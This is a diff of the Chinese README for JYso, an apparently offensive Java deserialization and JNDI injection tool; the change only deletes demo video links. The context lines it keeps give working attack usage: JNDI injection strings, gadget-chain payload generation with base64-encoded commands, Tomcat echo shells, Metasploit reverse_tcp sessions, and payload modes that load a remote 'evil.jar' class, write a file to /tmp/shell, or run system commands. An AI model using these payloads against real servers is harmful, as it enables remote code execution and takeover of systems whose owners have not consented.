@@ -49,14 +49,10 @@ Usage: java -jar JYso-[version].jar -j [options]
 java -jar JYso-[version].jar -j -i 127.0.0.1
 ```
 
-[![asciicast](https://asciinema.org/a/IpKImm029Km6tLuq7FQ3s5kp0.svg)](https://asciinema.org/a/IpKImm029Km6tLuq7FQ3s5kp0)
-
 + 需要账号密码认证的情况下
 ```shell
 java -jar JYso-[version].jar -j -i 127.0.0.1 -u "dc=ex" -p "123456"
 ```
-
-[![asciicast](https://asciinema.org/a/jDcFyUJWfkXRbbYyIkt919x0n.svg)](https://asciinema.org/a/jDcFyUJWfkXRbbYyIkt919x0n)
 
 + 对于BCEL这种超长请求，可以从http处取参，来减少请求长度
 
@@ -196,8 +192,6 @@ ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/LWNoIENvb2tpZXNz
 ```
 java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" 
 ```
-
-[![asciicast](https://asciinema.org/a/klr7MiYqJh0Pb58tggQPwIu1t.svg)](https://asciinema.org/a/klr7MiYqJh0Pb58tggQPwIu1t)
 
 - 支持tomcatBypass路由直接上线msf：
 - 使用msf的java/meterpreter/reverse_tcp开启监听
@@ -370,8 +364,6 @@ ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscoll
 java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
 ```
 
-[![asciicast](https://asciinema.org/a/pJRKbt1dza4zb9nz8BaCJFWDt.svg)](https://asciinema.org/a/pJRKbt1dza4zb9nz8BaCJFWDt)
-
 ---
 
 # Gadget
@@ -513,43 +505,23 @@ java -jar JYso-[version].jar -y -g [payload] -p '[command]' -i -f evil.ser
 
 - TS ：Thread Sleep - 通过 `Thread.sleep()` 的方式来检查是否存在反序列化漏洞，使用命令：`TS-10`
 
-[![asciicast](https://asciinema.org/a/q4VmDGKKIhCtdt1kTidULQ3vf.svg)](https://asciinema.org/a/q4VmDGKKIhCtdt1kTidULQ3vf)
-
 - RC ：Remote Call - 通过 `URLClassLoader.loadClass()` 来调用远程恶意类并初始化，使用命令：`RC-http://xxxx.com/evil.jar#EvilClass`
-
-[![asciicast](https://asciinema.org/a/LW3fCFfaN4qVEbWQDEUlEPxis.svg)](https://asciinema.org/a/LW3fCFfaN4qVEbWQDEUlEPxis)
 
 - WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，使用命令：`WF-/tmp/shell#d2hvYW1p`
 
-[![asciicast](https://asciinema.org/a/lxp3cNBxNqbsL7LdzLD8Ydjfw.svg)](https://asciinema.org/a/lxp3cNBxNqbsL7LdzLD8Ydjfw)
-
 - PB ：ProcessBuilder 通过 `ProcessBuilder.start()` 来执行系统命令，使用命令 `PB-lin-d2hvYW1p` / `PB-win-d2hvYW1p`分别在不同操作系统执行命令
-
-[![asciicast](https://asciinema.org/a/yppaIpNnw4Qz3VShnpOkZVlda.svg)](https://asciinema.org/a/yppaIpNnw4Qz3VShnpOkZVlda)
 
 - SE ：ScriptEngine - 通过 `ScriptEngineManager.getEngineByName('js').eval()` 来解析 JS 代码调用 Runtime 执行命令，使用命令 `SE-d2hvYW1`
 
-[![asciicast](https://asciinema.org/a/0KwfU5ohj5CK55pKVb99dqykq.svg)](https://asciinema.org/a/0KwfU5ohj5CK55pKVb99dqykq)
-
 - DL ：DNS LOG - 通过 `InetAddress.getAllByName()` 来触发 DNS 解析，使用命令 `DL-xxxdnslog.cn`
-
-[![asciicast](https://asciinema.org/a/lqCannTUPB72JoXgcypO9VIe0.svg)](https://asciinema.org/a/lqCannTUPB72JoXgcypO9VIe0)
 
 - HL ：HTTP LOG - 通过 `URL.getContent()` 来触发 HTTP LOG，使用命令 `HL-http://xxx.com`
 
-[![asciicast](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu.svg)](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu)
-
 - BC ：BCEL Classloader - 通过 `..bcel...ClassLoader.loadClass().newInstance()` 来加载 BCEL 类字节码，使用命令 `BC-$BCEL$xxx`，也可以使用 `BC-EX-TomcatEcho` 或 `BC-LF-/tmp/aaa.class` 来执行高级功能
-
-[![asciicast](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu.svg)](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu)
 
 - JD ：JNDI Lookup - 通过 `InitialContext.lookup()` 来触发 JNDI 注入，使用命令 `JD-ldap://xxx/xx`
 
-[![asciicast](https://asciinema.org/a/MnWeVV3UAk84qJjXFe8sGSfJo.svg)](https://asciinema.org/a/MnWeVV3UAk84qJjXFe8sGSfJo)
-
 - 其他：普通命令执行 - 通过 `Runtime.getRuntime().exec()` 执行系统命令，使用命令 `whoami`
-
-[![asciicast](https://asciinema.org/a/4McfU8mAzrzYTGz79BoyWcBT2.svg)](https://asciinema.org/a/4McfU8mAzrzYTGz79BoyWcBT2)
 
 这里需要注意的是，使用 PB 执行系统命令、WF 写入文件的内容、SE 执行命令时，为了防止传参错误，需要 **对传入的命令使用 base64 编码**
 
